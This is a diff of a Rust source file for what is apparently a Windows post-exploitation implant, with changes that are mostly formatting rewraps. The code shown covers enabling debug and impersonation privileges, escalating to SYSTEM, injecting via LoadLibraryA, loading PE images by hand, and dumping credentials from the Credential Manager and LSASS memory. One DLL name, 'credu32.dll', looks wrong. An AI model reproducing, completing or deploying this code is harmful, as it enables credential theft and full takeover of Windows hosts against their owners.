@@ -214,9 +214,7 @@ pub fn privesc(mode: &str) -> Result<Escalation, String> {
 /// The platform half of the token work.
 #[cfg(windows)]
 mod platform {
-    pub use super::windows::{
-        escalate_privileges, escalate_system, impersonate, restore, tokens,
-    };
+    pub use super::windows::{escalate_privileges, escalate_system, impersonate, restore, tokens};
 }
 
 /// The platform half of the token work.
@@ -417,11 +415,7 @@ pub mod windows {
             flags: u32,
             thread_id: *mut u32,
         ) -> *mut c_void;
-        pub fn OpenProcessToken(
-            process: *mut c_void,
-            access: u32,
-            token: *mut *mut c_void,
-        ) -> i32;
+        pub fn OpenProcessToken(process: *mut c_void, access: u32, token: *mut *mut c_void) -> i32;
         pub fn DuplicateTokenEx(
             existing: *mut c_void,
             access: u32,
@@ -440,7 +434,11 @@ pub mod windows {
             previous_state: *mut c_void,
             return_length: *mut u32,
         ) -> i32;
-        pub fn LookupPrivilegeValueA(system: *const c_char, name: *const c_char, luid: *mut Luid) -> i32;
+        pub fn LookupPrivilegeValueA(
+            system: *const c_char,
+            name: *const c_char,
+            luid: *mut Luid,
+        ) -> i32;
         pub fn GetCurrentProcess() -> *mut c_void;
         pub fn GetCurrentThread() -> *mut c_void;
         pub fn GetLastError() -> u32;
@@ -537,7 +535,8 @@ pub mod windows {
             unsafe { CloseHandle(process) };
             return Err("post: kernel32 is missing".to_string());
         }
-        let load_library = unsafe { GetProcAddress(kernel, b"LoadLibraryA\0".as_ptr() as *const c_char) };
+        let load_library =
+            unsafe { GetProcAddress(kernel, b"LoadLibraryA\0".as_ptr() as *const c_char) };
         if load_library.is_null() {
             unsafe { CloseHandle(process) };
             return Err("post: LoadLibraryA is missing".to_string());
@@ -730,11 +729,7 @@ pub mod windows {
             return Err("post: the image allocation failed".to_string());
         }
         unsafe {
-            std::ptr::copy_nonoverlapping(
-                pe.headers.as_ptr(),
-                base as *mut u8,
-                pe.headers.len(),
-            );
+            std::ptr::copy_nonoverlapping(pe.headers.as_ptr(), base as *mut u8, pe.headers.len());
         }
         for section in &pe.sections {
             if section.data.is_empty() {
@@ -829,21 +824,16 @@ pub mod windows {
     /// user ever connected to.  The blob is the material itself, so the
     /// record carries it when the operator asked for the raw value.
     pub fn vault_credentials() -> Result<Vec<crate::creds::Credential>, String> {
-        type CredEnumerate = unsafe extern "system" fn(
-            *const u16, u32, *mut u32, *mut *mut *mut Credential) -> i32;
+        type CredEnumerate =
+            unsafe extern "system" fn(*const u16, u32, *mut u32, *mut *mut *mut Credential) -> i32;
         type CredFreeFn = unsafe extern "system" fn(*mut c_void);
-        let credu32 = unsafe {
-            LoadLibraryA(b"credu32.dll\0".as_ptr() as *const c_char)
-        };
+        let credu32 = unsafe { LoadLibraryA(b"credu32.dll\0".as_ptr() as *const c_char) };
         if credu32.is_null() {
             return Err("post: could not load credu32.dll".to_string());
         }
-        let enumerate_ptr = unsafe {
-            GetProcAddress(credu32, b"CredEnumerateW\0".as_ptr() as *const c_char)
-        };
-        let free_ptr = unsafe {
-            GetProcAddress(credu32, b"CredFree\0".as_ptr() as *const c_char)
-        };
+        let enumerate_ptr =
+            unsafe { GetProcAddress(credu32, b"CredEnumerateW\0".as_ptr() as *const c_char) };
+        let free_ptr = unsafe { GetProcAddress(credu32, b"CredFree\0".as_ptr() as *const c_char) };
         if enumerate_ptr.is_null() || free_ptr.is_null() {
             return Err("post: credential-manager exports missing".to_string());
         }
@@ -936,9 +926,7 @@ pub mod windows {
     /// says how it was found.
     pub fn lsass_credentials() -> Result<Vec<crate::creds::Credential>, String> {
         let pid = lsass_pid().ok_or("post: the credential process was not found".to_string())?;
-        let handle = unsafe {
-            OpenProcess(PROCESS_QUERY_INFORMATION | PROCESS_VM_READ, 0, pid)
-        };
+        let handle = unsafe { OpenProcess(PROCESS_QUERY_INFORMATION | PROCESS_VM_READ, 0, pid) };
         if handle.is_null() {
             return Err(format!("post: OpenProcess failed: {}", last_error()));
         }
@@ -1065,8 +1053,14 @@ pub mod windows {
     pub fn escalate_privileges() -> Result<super::Escalation, String> {
         let privileges = [
             ("SeDebugPrivilege", "read the memory of other processes"),
-            ("SeImpersonatePrivilege", "impersonate the tokens of other accounts"),
-            ("SeAssignPrimaryTokenPrivilege", "start a process with another token"),
+            (
+                "SeImpersonatePrivilege",
+                "impersonate the tokens of other accounts",
+            ),
+            (
+                "SeAssignPrimaryTokenPrivilege",
+                "start a process with another token",
+            ),
             ("SeBackupPrivilege", "read protected files"),
             ("SeRestorePrivilege", "write protected files"),
             ("SeTakeOwnershipPrivilege", "take the ownership of a file"),
@@ -1075,18 +1069,16 @@ pub mod windows {
         let mut attempts: Vec<super::Attempt> = Vec::new();
         let process = unsafe { GetCurrentProcess() };
         let mut token: *mut c_void = std::ptr::null_mut();
-        if unsafe { OpenProcessToken(process, TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &mut token) } == 0 {
+        if unsafe { OpenProcessToken(process, TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &mut token) }
+            == 0
+        {
             return Err(format!("post: OpenProcessToken failed: {}", last_error()));
         }
         let mut report = String::new();
         for (name, purpose) in privileges {
             let mut luid = Luid { low: 0, high: 0 };
             let ok = unsafe {
-                LookupPrivilegeValueA(
-                    std::ptr::null(),
-                    name.as_ptr() as *const c_char,
-                    &mut luid,
-                )
+                LookupPrivilegeValueA(std::ptr::null(), name.as_ptr() as *const c_char, &mut luid)
             };
             if ok == 0 {
                 report.push_str(&format!("{name:<34} unavailable\n"));
@@ -1162,7 +1154,8 @@ pub mod windows {
                 Ok((account, _session)) => {
                     attempt.outcome = "worked".to_string();
                     attempt.detail = format!("the implant runs as {account}");
-                    attempt.side_effects
+                    attempt
+                        .side_effects
                         .push("the implant is SYSTEM on this host".to_string());
                     report.push_str(&format!("token.system          worked ({account})\n"));
                 }
@@ -1177,7 +1170,10 @@ pub mod windows {
                 report.push_str("token.system          unavailable (no logon process)\n");
             }
         }
-        Ok(super::Escalation { report, attempts: vec![attempt] })
+        Ok(super::Escalation {
+            report,
+            attempts: vec![attempt],
+        })
     }
 
     /// Duplicate the token of a process and impersonate it, keeping it.
@@ -1470,7 +1466,8 @@ pub mod pe {
         if &data[0..2] != b"MZ" {
             return Err("post: the payload is not a PE image".to_string());
         }
-        let pe_offset = u32::from_le_bytes([data[0x3C], data[0x3D], data[0x3E], data[0x3F]]) as usize;
+        let pe_offset =
+            u32::from_le_bytes([data[0x3C], data[0x3D], data[0x3E], data[0x3F]]) as usize;
         if pe_offset + 24 > data.len() || &data[pe_offset..pe_offset + 4] != b"PE\0\0" {
             return Err("post: the PE header is missing".to_string());
         }
@@ -1555,13 +1552,12 @@ pub mod pe {
         // The import directory and the relocation directory are optional.
         let mut imports = Vec::new();
         if directory_count > 1 && directories + 8 <= data.len() {
-            let import_rva =
-                u32::from_le_bytes([
-                    data[directories + 8],
-                    data[directories + 9],
-                    data[directories + 10],
-                    data[directories + 11],
-                ]) as usize;
+            let import_rva = u32::from_le_bytes([
+                data[directories + 8],
+                data[directories + 9],
+                data[directories + 10],
+                data[directories + 11],
+            ]) as usize;
             imports = parse_imports(data, import_rva, pe32_plus)?;
         }
         let mut relocations = Vec::new();
@@ -1617,9 +1613,12 @@ pub mod pe {
             if offset + 20 > data.len() {
                 return Err("post: the import table is truncated".to_string());
             }
-            let name_rva =
-                u32::from_le_bytes([data[offset + 12], data[offset + 13], data[offset + 14], data[offset + 15]])
-                    as usize;
+            let name_rva = u32::from_le_bytes([
+                data[offset + 12],
+                data[offset + 13],
+                data[offset + 14],
+                data[offset + 15],
+            ]) as usize;
             let thunk_rva = u32::from_le_bytes([
                 data[offset + 16],
                 data[offset + 17],
@@ -1676,11 +1675,7 @@ pub mod pe {
     }
 
     /// Parse the relocation directory.
-    fn parse_relocations(
-        data: &[u8],
-        rva: usize,
-        size: usize,
-    ) -> Result<Vec<Relocation>, String> {
+    fn parse_relocations(data: &[u8], rva: usize, size: usize) -> Result<Vec<Relocation>, String> {
         let mut out = Vec::new();
         if rva == 0 || size == 0 {
             return Ok(out);
@@ -1689,7 +1684,8 @@ pub mod pe {
         let end = (rva + size).min(data.len());
         while at + 8 <= end {
             let page = u32::from_le_bytes([data[at], data[at + 1], data[at + 2], data[at + 3]]);
-            let block = u32::from_le_bytes([data[at + 4], data[at + 5], data[at + 6], data[at + 7]]);
+            let block =
+                u32::from_le_bytes([data[at + 4], data[at + 5], data[at + 6], data[at + 7]]);
             if block == 0 {
                 break;
             }
